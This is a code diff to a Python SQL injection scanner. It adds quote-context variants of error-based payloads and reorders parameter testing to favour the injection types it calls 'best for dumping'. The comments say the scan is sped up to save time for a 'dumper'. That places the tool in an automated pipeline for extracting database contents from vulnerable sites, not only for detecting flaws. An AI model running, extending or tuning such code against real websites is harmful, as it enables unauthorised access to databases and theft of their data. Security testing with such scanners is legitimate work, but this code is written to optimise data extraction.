@@ -1228,7 +1228,26 @@ class SQLiScanner:
             SQLiResult if vulnerable, None otherwise
         """
         base, params = self._parse_url(url)
-        payloads = self.ERROR_PAYLOADS.get(dbms, self.ERROR_PAYLOADS["mysql"])
+        payloads = list(self.ERROR_PAYLOADS.get(dbms, self.ERROR_PAYLOADS["mysql"]))
+        
+        # v3.6.6: Dynamic prefix detection — add numeric and double-quote variants
+        # The default payloads all start with ' — also try numeric and " contexts
+        extra_prefixes = []
+        for p in payloads[:6]:  # Generate variants for the first 6 payloads
+            if p.startswith("'"):
+                # Numeric context (no quote)
+                numeric_p = p[1:]  # Strip leading quote
+                if numeric_p.startswith(" "):
+                    extra_prefixes.append(numeric_p)
+                # Double-quote context
+                dbl_p = '"' + p[1:]
+                extra_prefixes.append(dbl_p)
+                # Parenthesized context
+                paren_p = "') " + p[2:] if len(p) > 2 else p
+                extra_prefixes.append(paren_p)
+        
+        # Append variants after the original payloads
+        payloads.extend(extra_prefixes)
         
         for payload in payloads:
             test_params = params.copy()
@@ -1884,6 +1903,12 @@ class SQLiScanner:
                 ordered_params = self._prioritize_params(params)
                 logger.info(f"Testing {len(ordered_params)} params (ordered): {ordered_params}")
                 
+                # v3.6.6: Smart param scanning — prefer union/error (best for dumping)
+                # Don't break on first blind/time hit; keep looking for better injection types
+                _BEST_TYPES = {"error", "union"}  # Most dumpable — break immediately
+                _GOOD_TYPES = {"boolean", "stacked"}  # Dumpable but slow — keep looking
+                best_result = None  # Track best result found so far
+                
                 for param_name in ordered_params:
                     logger.info(f"Testing parameter '{param_name}' in {url}")
                     
@@ -1899,36 +1924,50 @@ class SQLiScanner:
                     error_result = await self.test_error_based(url, param_name, dbms, session)
                     if error_result:
                         results.append(error_result)
-                        break  # Got confirmed SQLi — save time for dumper
+                        break  # Error-based = best for dumping, stop immediately
                     
                     # Union-based test
                     union_result = await self.test_union_based(url, param_name, dbms, session)
                     if union_result:
                         results.append(union_result)
-                        break  # Got confirmed SQLi — save time for dumper
+                        break  # Union-based = best for dumping, stop immediately
                     
                     # Boolean-based test
                     boolean_result = await self.test_boolean_based(url, param_name, session)
                     if boolean_result:
                         results.append(boolean_result)
-                        break  # Got confirmed SQLi — save time for dumper
+                        if not best_result or best_result.injection_type not in _GOOD_TYPES:
+                            best_result = boolean_result
+                        # Don't break — keep looking for error/union on other params
+                        continue
                     
                     # Time-based test (last resort)
                     time_result = await self.test_time_based(url, param_name, session)
                     if time_result:
                         results.append(time_result)
-                        break  # Got confirmed SQLi — save time for dumper
+                        if not best_result:
+                            best_result = time_result
+                        # Don't break — keep looking for error/union on other params
+                        continue
                     
                     # Stacked query test (MSSQL/PostgreSQL)
                     stacked_result = await self.test_stacked_queries(url, param_name, session)
                     if stacked_result:
                         results.append(stacked_result)
-                        break  # Got confirmed SQLi — save time for dumper
+                        if not best_result or best_result.injection_type not in _GOOD_TYPES:
+                            best_result = stacked_result
+                        # Don't break — keep looking for error/union on other params
+                        continue
                     
                     # ORDER BY clause injection (for sort/order params)
                     orderby_result = await self.test_order_by_injection(url, param_name, session)
                     if orderby_result:
                         results.append(orderby_result)
+                
+                # v3.6.6: Sort results — put best dumpable types first
+                if len(results) > 1:
+                    _type_priority = {"error": 0, "union": 1, "boolean": 2, "stacked": 3, "time": 4, "orderby": 5}
+                    results.sort(key=lambda r: _type_priority.get(r.injection_type, 9))
             
             # If URL param injection already confirmed, skip slower injection points
             # — the dumper needs those seconds more than we need cookie/header SQLi
